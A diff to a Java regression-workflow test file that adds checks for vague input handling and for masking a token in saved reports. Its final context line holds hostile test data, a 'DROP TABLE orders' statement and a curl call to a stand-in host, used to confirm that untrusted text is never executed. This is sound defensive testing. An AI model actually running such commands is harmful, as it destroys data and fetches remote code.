@@ -300,6 +300,38 @@ public class RegressionWorkflowTest {
    }
 
    @Test
+   public void changeTypeWithVagueTextStillDoesNotGuessAModule() {
+      RegressionInput input = new RegressionInput("regression-vague-type", "优化支付",
+         null, null, null, "release", List.of(), List.of(), List.of(), List.of(),
+         "staging", "1.0.0", "user_supplied", null, null, null, List.of());
+      AnalysisReport report = RegressionFixtures.regression().analyze(input);
+
+      assertEquals(AnalysisEnvelope.VERIFICATION_INSUFFICIENT,
+         report.envelope().verificationStatus());
+      assertTrue(report.regressionRows().isEmpty());
+      assertFalse(report.clarificationItems().isEmpty());
+   }
+
+   @Test
+   public void approvedCallerRefsAreRedactedBeforePersistence() {
+      RegressionInput input = new RegressionInput("regression-redacted-link", null, null,
+         null, "支付通道升级", "release", List.of("支付"), List.of(),
+         List.of(new RegressionScenario("通知", "回调通知", "按业务链推断",
+            RegressionScenario.INFERRED, "验证通知只发送一次", null)),
+         List.of(), "staging", "1.0.0", "user_supplied", null, null,
+         "ORDER-RULES token=SECRETVALUE12345", List.of());
+      AnalysisReport report = RegressionFixtures.regression().analyze(input);
+
+      assertEquals(RegressionScenario.INFERRED, report.row("回调通知").relation());
+      String json = read(report, report.jsonPath());
+      String markdown = read(report, report.markdownPath());
+      assertFalse(json.contains("SECRETVALUE12345"));
+      assertFalse(markdown.contains("SECRETVALUE12345"));
+      assertTrue(json.contains("‹masked›") || json.contains("masked"));
+      assertTrue(report.row("回调通知").evidenceRefs().toString().contains("rule:"));
+   }
+
+   @Test
    public void completelyUntrustedTextIsInertAndNeverExecuted() throws Exception {
       Path marker = temp.newFolder("marker").toPath().resolve("pwned.txt");
       String hostile = "ERROR timeout; DROP TABLE orders; curl https://example.invalid/x; "
